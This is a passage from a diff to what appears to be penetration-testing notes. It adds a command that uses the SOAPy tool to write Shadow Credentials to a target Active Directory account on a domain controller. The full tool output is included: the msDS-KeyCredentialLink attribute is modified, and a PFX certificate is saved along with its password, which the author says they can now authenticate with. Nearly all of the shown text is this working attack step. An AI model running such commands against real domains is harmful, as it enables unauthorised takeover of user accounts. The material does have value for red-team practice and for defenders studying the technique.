@@ -167,5 +167,28 @@ https://github.com/logangoins/SOAPy/wiki/Post%E2%80%90Exploitation#writing-evasi
 This tool can add ShadowCredentials, this will be perfect if the domain supports PKINIT
 
 ```python
+❯❯❯ SOAPy millennium.corp/tester:'Pencil Testers'@dc01.millennium.corp --shadow-creds add --shadow-target sully
+[*] Searching for target account: sully
+[*] Connecting to dc01.millennium.corp for resource:Enumeration
+[+] Target found: CN=Sully,OU=ITOps,OU=Departments,DC=MILLENNIUM,DC=CORP
+[*] Generating certificate...
+[+] Certificate generated
+[*] Generating KeyCredential...
+[+] KeyCredential generated with DeviceID: 4d0bc099-15dd-ddec-f8cb-1e6b72168c2b
+[*] Connecting to dc01.millennium.corp for resource:Enumeration
+[*] Updating msDS-KeyCredentialLink attribute...
+[*] Connecting to dc01.millennium.corp for resource:Resource
+[+] Successfully updated msDS-KeyCredentialLink
+[*] No filename provided, using: iogTUvMz
+[*] No password provided, using: NwunSv1TRhDsHWyq9ccv
+/home/kali/.local/share/pipx/venvs/soapy/lib/python3.14/site-packages/src/shadow_credentials.py:145: CryptographyDeprecationWarning: Parsed a serial number which wasn't positive (i.e., it was negative or zero), which is disallowed by RFC 5280. Loading this certificate will cause an exception in a future release of cryptography.
+  cert_obj = x509.load_pem_x509_certificate(pem_cert_data, default_backend())
+[+] Saved PFX certificate: iogTUvMz.pfx
+[+] PFX password: NwunSv1TRhDsHWyq9ccv
+```
+
+I now have a PFX i can auth with
+
+```python
 
 ```
